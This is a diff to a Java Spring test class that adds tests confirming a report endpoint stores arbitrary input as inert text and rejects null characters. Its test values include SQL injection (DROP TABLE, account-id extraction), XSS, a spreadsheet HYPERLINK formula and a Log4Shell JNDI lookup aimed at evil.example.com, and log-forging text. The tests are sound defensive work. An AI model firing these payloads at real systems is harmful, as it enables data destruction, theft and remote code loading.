@@ -6,6 +6,8 @@ import static org.springframework.security.test.web.servlet.request.SecurityMock
 import java.util.List;
 import org.junit.jupiter.api.BeforeEach;
 import org.junit.jupiter.api.Test;
+import org.junit.jupiter.params.ParameterizedTest;
+import org.junit.jupiter.params.provider.ValueSource;
 import org.springframework.beans.factory.annotation.Autowired;
 import org.springframework.http.MediaType;
 import org.springframework.jdbc.core.simple.JdbcClient;
@@ -13,6 +15,7 @@ import org.springframework.test.web.servlet.assertj.MockMvcTester;
 import org.springframework.test.web.servlet.assertj.MvcTestResult;
 import tieout.ApiTest;
 import tieout.admin.AdminBrowser;
+import tools.jackson.databind.json.JsonMapper;
 
 @ApiTest
 class ReportTest {
@@ -77,6 +80,28 @@ class ReportTest {
             assertThat(send("10.0.1.3", body)).as(body).hasStatus(400);
         }
         assertThat(jdbc.sql("SELECT count(*) FROM report").query(Integer.class).single()).isZero();
+    }
+
+    @ParameterizedTest
+    @ValueSource(strings = {
+        "'); DROP TABLE report; --",
+        "' || (SELECT string_agg(id::text, ',') FROM account) || '",
+        "<script>alert(1)</script><img src=x onerror=alert(1)>",
+        "=HYPERLINK(\"https://evil.example.com\",\"열기\")",
+        "한 줄\r\n2026-12-30 ERROR 지어낸 로그",
+        "${jndi:ldap://evil.example.com/a} :note ? %s",
+    })
+    void whateverIsWrittenIsOnlyText(String text) {
+        String quoted = new JsonMapper().writeValueAsString(text);
+        assertThat(send("10.0.1." + Math.floorMod(text.hashCode(), 200), """
+                {"rceptNo": "%s", "item": %s, "note": %s}""".formatted(FILING, quoted, quoted))).hasStatus(204);
+        assertThat(jdbc.sql("SELECT note FROM report").query(String.class).single()).isEqualTo(text);
+        assertThat(jdbc.sql("SELECT item FROM report").query(String.class).single()).isEqualTo(text);
+    }
+
+    @Test
+    void aNullCharacterIsRefusedBeforeTheDatabase() {
+        assertThat(send("10.0.2.1", "{\"note\": \"가\\u0000나\"}")).hasStatus(400);
     }
 
     @Test
